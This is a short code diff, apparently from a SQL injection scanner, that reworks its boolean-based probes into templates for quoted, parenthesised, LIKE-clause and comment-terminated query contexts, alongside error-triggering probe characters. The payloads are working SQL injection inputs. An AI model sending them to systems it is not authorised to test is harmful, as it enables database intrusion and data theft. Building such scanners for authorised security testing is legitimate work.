@@ -36,15 +36,16 @@ DBMS_ERRORS: list[tuple[str, re.Pattern]] = [
 # A quote that is *not* reflected back verbatim — so a hit means the DB parsed it.
 ERROR_PROBES = ["'", '"', "')", "';", "\\", "`"]
 
-# Boolean pairs: (true-condition, false-condition). The true one should look
-# like the original response, the false one should differ.
-BOOLEAN_PAIRS = [
-    ("' AND '1'='1", "' AND '1'='2"),
-    ("' AND 1=1-- -", "' AND 1=2-- -"),
-    ('" AND "1"="1', '" AND "1"="2'),
-    (" AND 1=1", " AND 1=2"),
-    (" AND 1=1-- -", " AND 1=2-- -"),
-    (") AND ('1'='1", ") AND ('1'='2"),
+# Where the value may sit in the query; {} is replaced by a condition. Each form
+# stays valid SQL without a comment, so what follows the value does not matter.
+BOOLEAN_CONTEXTS = [
+    " AND {}",                      # id = 1
+    "' AND {} AND '1'='1",          # name = 'x'
+    '" AND {} AND "1"="1',          # name = "x"
+    ") AND {} AND (1=1",            # (id = 1)
+    "') AND {} AND ('1'='1",        # (name = 'x')
+    "%' AND {} AND '%'='",          # name LIKE '%x%'
+    "' AND {}-- -",                 # anything after the value is cut off
 ]
 
 # Time-based payloads per DBMS; {S} is replaced with the delay in seconds.
